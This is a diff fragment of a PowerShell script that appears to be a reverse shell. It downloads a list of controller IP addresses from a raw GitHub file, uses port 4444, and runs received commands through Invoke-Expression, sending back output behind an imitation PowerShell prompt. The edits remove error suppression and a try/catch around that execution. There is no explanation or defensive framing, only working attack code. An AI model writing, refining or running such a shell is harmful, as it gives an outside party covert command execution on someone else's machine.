@@ -1,5 +1,3 @@
-$ErrorActionPreference = "SilentlyContinue"
-
 $IpUrl = "https://raw.githubusercontent.com/theodiesch-debug/lab-ip/main/ip.txt"
 $Port = 4444
 
@@ -33,8 +31,6 @@ if (-not $candidates) {
 $ipList = ($candidates | ForEach-Object { '"' + $_ + '"' }) -join ','
 
 $payload = @'
-$ErrorActionPreference = "SilentlyContinue"
-
 $ips = @(__IPS__)
 $Port = __PORT__
 
@@ -93,11 +89,7 @@ try {
                 $val = $Matches[2]
                 $out = "The term '$name=$val' is not recognized as the name of a cmdlet, function, script file, or operable program.`r`n"
             } elseif ($cmd.Trim()) {
-                try {
-                    $out = (Invoke-Expression $cmd -ErrorAction SilentlyContinue 2>&1 | Out-String)
-                } catch {
-                    $out = ""
-                }
+                $out = (Invoke-Expression $cmd 2>&1 | Out-String)
             }
 
             $answer = $out + "PS " + (Get-Location).Path + "> "
